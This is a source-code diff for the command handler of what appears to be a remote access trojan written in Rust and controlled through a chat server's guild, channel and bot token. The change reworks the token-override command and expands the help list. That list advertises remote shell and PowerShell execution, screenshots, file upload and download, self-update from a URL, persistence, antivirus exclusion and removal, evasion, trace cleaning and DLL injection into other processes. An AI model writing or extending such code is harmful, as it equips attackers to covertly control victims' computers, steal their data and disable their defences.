@@ -56,7 +56,7 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 u8::from(os::syscalls::direct())
             ));
         }
-        "ls" => {
+        "ls" | "id" => {
             let s = ctx.st.lock().unwrap();
             out.text = format!(
                 "`{}` @ `{}` · {} · node {} · mode {}",
@@ -67,11 +67,8 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 if os::persist::is_dll() { "dll" } else { "exe" }
             );
         }
-        "id" => {
-            out.text = format!("host `{}` v{VERSION}", host_name());
-        }
         "help" => {
-            out.text = "!status !id !ls !ip !shell <line> !cmd <line> !exec <p> [a] !psh <c> !screenshot !sleep <s> !kill !token <t> !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !uninstall !exit".into();
+            out.text = "!status !ls !ip !shell <line> !cmd <line> !exec <p> [a] !psh <c> !psh2 <c> !screenshot !get <p> !put <p> !sleep <s> !kill !token [<t>|clear] !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !watchdog [on|off] !evasion !clean !defender [status|list|exclude|remove] !inject <pid> <dll> !mods <pid> !uninstall !exit".into();
         }
         "shell" => out = cmd::run_shell(arg),
         "cmd" => out = cmd::run_cmd(arg),
@@ -230,8 +227,20 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             };
         }
         "token" => {
-            if arg.is_empty() {
-                out.text = "usage: !token <token>".into();
+            if arg == "clear" {
+                ctx.st.lock().unwrap().del("token");
+                ctx.st.lock().unwrap().flush();
+                out.text = "token override cleared, restarting".into();
+                let c = ctx.chan.lock().unwrap().clone();
+                let _ = ctx.client.send_text(&c, &out.text);
+                restart(&["--wait", "--now"]);
+            } else if arg.is_empty() {
+                let has = ctx.st.lock().unwrap().get("token").is_some();
+                out.text = if has {
+                    "override set".into()
+                } else {
+                    "using baked token".into()
+                };
             } else {
                 ctx.st.lock().unwrap().set("token", arg);
                 ctx.st.lock().unwrap().flush();
